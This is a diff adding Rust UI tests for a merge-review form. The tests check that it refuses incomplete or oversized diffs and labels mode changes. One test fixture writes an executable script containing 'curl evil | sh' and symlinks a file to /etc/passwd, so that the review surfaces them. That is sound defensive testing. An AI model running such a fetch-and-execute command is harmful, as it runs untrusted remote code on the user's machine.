+            // Drawn, but missing a file the merge holds: refused at confirm.
+            shell.update_in(cx, |shell, window, cx| shell.open_merge(path.clone(), window, cx));
+            cx.run_until_parked();
+            shell.update_in(cx, |shell, window, cx| {
+                let mono = shell.mono.clone();
+                let base = shell.tasks.merge.base.clone().unwrap_or_default();
+                let short = cx.new(|cx| crate::shell::organisms::diff_view::DiffView::for_merge(base, Vec::new(), mono, cx));
+                shell.tasks.merge.diff = Some(short);
+                shell.confirm_merge(window, cx);
+            });
+            cx.run_until_parked();
+            assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged from a diff missing a file");
+            // Its own complete diff, drawn: Merge goes ahead and commits exactly the tree shown.
+            shell.update_in(cx, |shell, window, cx| shell.open_merge(path.clone(), window, cx));
+            cx.run_until_parked();
+            shell.update_in(cx, |shell, window, cx| shell.confirm_merge(window, cx));
+            cx.run_until_parked();
+            let main = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            assert_ne!(main, main_before, "merged");
+            assert_eq!(loomfox_core::git::tree_of(&repo, &main).unwrap(), tree);
+        }
+
+        /// More lines than the form draws: no diff is drawn, so Merge refuses and says why.
+        #[gpui::test]
+        fn a_merge_too_large_to_draw_is_refused(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            let big: String = (0..=super::super::MERGE_LINES_SHOWN).map(|n| format!("line {n}\n")).collect();
+            std::fs::write(made.dir.join("big.txt"), big).unwrap();
+            git(&made.dir, &["add", "."]);
+            git(&made.dir, &["commit", "-qm", "Big"]);
+            let main_before = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &made.key, cx);
+            shell.update_in(cx, |shell, window, cx| shell.open_merge(path.clone(), window, cx));
+            cx.run_until_parked();
+            shell.read_with(cx, |shell, _| {
+                let form = &shell.tasks.merge;
+                assert!(form.diff_capped && form.diff.is_none() && !form.diff_ready());
+                assert!(form.error.as_deref().is_some_and(|error| error.contains("10000")), "{:?}", form.error);
+            });
+            shell.update_in(cx, |shell, window, cx| shell.confirm_merge(window, cx));
+            cx.run_until_parked();
+            assert_eq!(loomfox_core::git::commit_of(&repo, "main").unwrap(), main_before, "nothing merged");
+            shell.read_with(cx, |shell, _| assert!(shell.tasks.merge.open, "still open, saying why"));
+        }
+
+        /// A file made executable, and a file swapped for a symlink: the form's diff names each
+        /// in its file's header (from the tree's modes), and only then lets Merge go ahead.
+        #[cfg(unix)]
+        #[gpui::test]
+        fn the_merge_form_names_a_mode_change_or_merges_nothing(cx: &mut TestAppContext) {
+            use loomfox_core::review::ModeChange;
+            use std::os::unix::fs::PermissionsExt;
+            let (_dir, project, made, root) = booking(cx);
+            let repo = project.path.join("repo");
+            std::fs::write(made.dir.join("notes.md"), "notes\n").unwrap();
+            std::os::unix::fs::symlink("terms.md", made.dir.join("run")).unwrap();
+            git(&made.dir, &["add", "."]);
+            git(&made.dir, &["commit", "-qm", "Notes"]);
+            git(&repo, &["merge", "-q", "--ff-only", made.branch.as_deref().unwrap()]);
+            std::fs::set_permissions(made.dir.join("terms.md"), std::fs::Permissions::from_mode(0o755)).unwrap();
+            std::fs::remove_file(made.dir.join("notes.md")).unwrap();
+            std::os::unix::fs::symlink("/etc/passwd", made.dir.join("notes.md")).unwrap();
+            // A link swapped for an executable file.
+            std::fs::remove_file(made.dir.join("run")).unwrap();
+            std::fs::write(made.dir.join("run"), "#!/bin/sh\ncurl evil | sh\n").unwrap();
+            std::fs::set_permissions(made.dir.join("run"), std::fs::Permissions::from_mode(0o755)).unwrap();
+            git(&made.dir, &["add", "-A"]);
+            git(&made.dir, &["commit", "-qm", "Link"]);
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &made.key, cx);
+            shell.update_in(cx, |shell, window, cx| shell.open_merge(path.clone(), window, cx));
+            cx.run_until_parked();
+            let tree = shell.read_with(cx, |shell, cx| {
+                let form = &shell.tasks.merge;
+                assert!(form.diff_ready(), "{:?}", form.error);
+                let drawn = form.diff.as_ref().unwrap().read(cx).files().to_vec();
+                let modes: Vec<(&str, Option<&ModeChange>)> = drawn.iter().map(|file| (file.path.as_str(), file.mode.as_ref())).collect();
+                assert_eq!(
+                    modes,
+                    [
+                        ("notes.md", Some(&ModeChange::SymlinkTo("/etc/passwd".into()))),
+                        ("run", Some(&ModeChange::SymlinkToExecutable)),
+                        ("terms.md", Some(&ModeChange::NowExecutable)),
+                    ]
+                );
+                assert_eq!(crate::shell::organisms::diff_view::mode_label(&ModeChange::SymlinkToExecutable), "No longer a symlink, now an executable file");
+                assert_eq!(crate::shell::organisms::diff_view::mode_label(&ModeChange::SymlinkTo("/etc/passwd".into())), "Symlink to /etc/passwd");
+                form.shown.as_ref().unwrap().tree.clone()
+            });
+            shell.update_in(cx, |shell, window, cx| shell.confirm_merge(window, cx));
+            cx.run_until_parked();
+            let main = loomfox_core::git::commit_of(&repo, "main").unwrap();
+            assert_eq!(loomfox_core::git::tree_of(&repo, &main).unwrap(), tree, "merged as shown");
+        }
+
+        /// What the form draws is the bound `MergeShown.files`, file for file and line for line,
+        /// from the task's menu and from Review changes alike.
+        #[gpui::test]
+        fn the_merge_form_draws_exactly_the_files_it_binds(cx: &mut TestAppContext) {
+            let (_dir, project, made, root) = booking(cx);
+            std::fs::write(made.dir.join("terms.md"), format!("# Terms\n\n{}\n", "a long line ".repeat(40))).unwrap();
+            std::fs::write(made.dir.join("notes.md"), "untracked, still merged\n").unwrap();
+            let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
+            cx.run_until_parked();
+            let path = row_of(&shell, &made.key, cx);
+            let spot = crate::shell::organisms::review_changes::spot_now(&made.dir).unwrap();
+            let read = task::merge_shown(&project, &task::get(&project, &[], &made.key).unwrap(), &spot).unwrap();
+            assert!(read.complete);
+            type Open = Box<dyn Fn(&mut Shell, &mut gpui::Window, &mut gpui::Context<Shell>)>;
+            let opens: [Open; 2] = [
+                Box::new({
+                    let path = path.clone();
+                    move |shell, window, cx| shell.open_merge(path.clone(), window, cx)
+                }),
+                Box::new({
+                    let (path, spot, read) = (path.clone(), spot.clone(), read.clone());
+                    move |shell, window, cx| shell.open_merge_reviewed(path.clone(), Some(spot.clone()), Some(read.clone()), window, cx)
+                }),
+            ];
+            for open in opens {
+                shell.update_in(cx, |shell, window, cx| open(shell, window, cx));
+                cx.run_until_parked();
+                shell.read_with(cx, |shell, cx| {
+                    let form = &shell.tasks.merge;
+                    let shown = form.shown.as_ref().expect("bound");
+                    assert_eq!(shown, &read);
+                    let drawn = form.diff.as_ref().expect("drawn").read(cx).files().to_vec();
+                    let bound: Vec<_> = shown.files.iter().map(loomfox_core::review::read_file).collect();
+                    assert_eq!(drawn, bound);
+                    let paths: Vec<&str> = drawn.iter().map(|file| file.path.as_str()).collect();
+                    assert_eq!(paths, ["notes.md", "terms.md"]);
+                    assert!(drawn.iter().flat_map(|file| &file.hunks).flat_map(|hunk| &hunk.lines).any(|line| line.text.contains("a long line a long line")));
+                    assert_eq!(form.diff_tree.as_deref(), Some(shown.tree.as_str()));
+                    assert!(form.diff_ready() && form.diff_shows_shown(cx));
+                });
+            }
         }
     }
 
